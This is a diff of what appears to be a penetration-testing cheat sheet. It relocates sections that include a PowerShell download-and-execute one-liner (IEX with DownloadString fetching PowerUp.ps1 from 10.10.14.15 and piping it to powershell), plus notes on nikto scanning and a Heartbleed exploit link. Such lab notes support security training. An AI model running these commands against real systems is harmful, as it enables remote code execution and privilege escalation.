@@ -42,17 +42,7 @@ wget
 curl
 base64 encode file, copy contents, then paste where needed
 ```
-## Windows MISC
-```
-Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
-Full command to download and run file >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
-```
 
-## Linux MISC
-```
-Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
-Linux file system explained https://www.thegeekstuff.com/2010/09/linux-file-system-structure/
-```
 ## CMS Exploitation/Info 
 ```sh
 nikto -h [target ip][optional: port] » Default is port 80
@@ -279,3 +269,13 @@ __Heartbleed__
 * Older versions of Ubuntu and Apache servers are vulnerable
 * can check with nmap --script vuln [ip] or ssylyze --heartbleed [ip]
 * Usable exploit "heartbleed.py" at https://gist.github.com/eelsivart/10174134
+
+## Windows MISC
+
+* Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
+* Full command to download and run file >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
+
+## Linux MISC
+
+* Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
+* Linux file system explained https://www.thegeekstuff.com/2010/09/linux-file-system-structure/
